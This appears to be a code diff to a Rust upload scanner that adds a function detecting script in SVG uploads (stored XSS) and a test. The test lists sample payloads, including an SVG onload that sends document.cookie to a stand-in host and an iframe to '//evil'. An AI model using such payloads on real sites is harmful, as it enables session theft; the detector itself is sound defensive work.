@@ -290,9 +290,123 @@ pub fn shell_content(lower: &str, out: &mut Vec<Hit>) {
     }
 }
 
+/// Script in an uploaded SVG (`lower`: normalized lowercase text). An image is the one upload an
+/// application serves back from its own origin without a second thought (avatars, logos), so the
+/// script runs with the viewer's session: stored XSS. Plain drawings (Inkscape, Illustrator,
+/// draw.io) carry none of these. HTML uploads are left alone: static sites and exported reports
+/// carry scripts by design and are expected to be served from a separate origin.
+pub fn active_content(lower: &str, out: &mut Vec<Hit>) {
+    let b = lower.as_bytes();
+    let find = |n: &str| memchr::memmem::find(b, n.as_bytes());
+    if find("<svg").is_none() {
+        return;
+    }
+    let mut hit = |at: usize| {
+        out.push(Hit {
+            rule: Rule::UploadActiveContent,
+            start: at,
+            end: (at + 80).min(b.len()),
+        });
+    };
+    if let Some(at) = find("<script") {
+        return hit(at);
+    }
+    // `javascript:` as a link or source (`href`, `xlink:href`, `src`, `action`, `formaction`).
+    let mut i = 0;
+    while let Some(p) = memchr::memmem::find(&b[i..], b"javascript:") {
+        let at = i + p;
+        i = at + 1;
+        let mut from = at.saturating_sub(24);
+        while !lower.is_char_boundary(from) {
+            from += 1;
+        }
+        let Some(before) = lower[from..at]
+            .trim_end_matches([' ', '\t', '\n', '\r', '"', '\''])
+            .strip_suffix('=')
+        else {
+            continue;
+        };
+        let before = before.trim_end();
+        if ["href", "src", "action", "formaction", "values", "to"]
+            .iter()
+            .any(|a| before.ends_with(a))
+        {
+            return hit(at);
+        }
+    }
+    // Event handler attribute inside a tag: `<svg onload=`, `<rect\nonclick =`.
+    let mut i = 0;
+    while let Some(p) = memchr::memmem::find(&b[i..], b"on") {
+        let at = i + p;
+        i = at + 2;
+        if at == 0
+            || !matches!(
+                b[at - 1],
+                b' ' | b'\t' | b'\n' | b'\r' | b'/' | b'"' | b'\''
+            )
+        {
+            continue;
+        }
+        let in_tag = match (lower[..at].rfind('<'), lower[..at].rfind('>')) {
+            (Some(lt), Some(gt)) => lt > gt,
+            (Some(_), None) => true,
+            _ => false,
+        };
+        if !in_tag {
+            continue;
+        }
+        let mut k = at + 2;
+        while k < b.len() && b[k].is_ascii_lowercase() {
+            k += 1;
+        }
+        if k - at < 5 {
+            continue;
+        }
+        while k < b.len() && matches!(b[k], b' ' | b'\t' | b'\n' | b'\r') {
+            k += 1;
+        }
+        if b.get(k) == Some(&b'=') {
+            return hit(at);
+        }
+    }
+    if let Some(at) = ["<iframe", "<embed", "<object"]
+        .iter()
+        .find_map(|t| find(t))
+    {
+        hit(at);
+    }
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn script_in_svg_uploads() {
+        let flagged = |doc: &str| {
+            let mut out = Vec::new();
+            active_content(&doc.to_lowercase(), &mut out);
+            !out.is_empty()
+        };
+        for bad in [
+            r#"<svg xmlns="http://www.w3.org/2000/svg"><script>alert(document.domain)</script></svg>"#,
+            r#"<svg xmlns="http://www.w3.org/2000/svg" onload="fetch('//x/'+document.cookie)"/>"#,
+            "<svg>\n<rect width=\"1\"\nonclick =\"x()\"/></svg>",
+            r#"<svg><a xlink:href="javascript:alert(1)"><text>hi</text></a></svg>"#,
+            r#"<svg><animate attributeName="href" values="javascript:alert(1)"/></svg>"#,
+            r#"<svg><foreignObject><iframe src="//evil"></iframe></foreignObject></svg>"#,
+        ] {
+            assert!(flagged(bad), "{bad}");
+        }
+        for good in [
+            r#"<?xml version="1.0"?><svg xmlns="http://www.w3.org/2000/svg" xmlns:inkscape="http://www.inkscape.org/namespaces/inkscape" width="24" height="24"><path d="M0 0h24v24H0z" inkscape:connector-curvature="0" style="opacity:1"/><text>Click on = here, javascript: the good parts</text></svg>"#,
+            r#"<svg><foreignObject><div xmlns="http://www.w3.org/1999/xhtml">Label</div></foreignObject></svg>"#,
+            "PNG\u{1a}<script>binary noise without markup",
+            "<!DOCTYPE html><html><body><script src=\"/app.js\"></script></body></html>",
+        ] {
+            assert!(!flagged(good), "{good}");
+        }
+    }
 
     #[test]
     fn filename_extensions() {
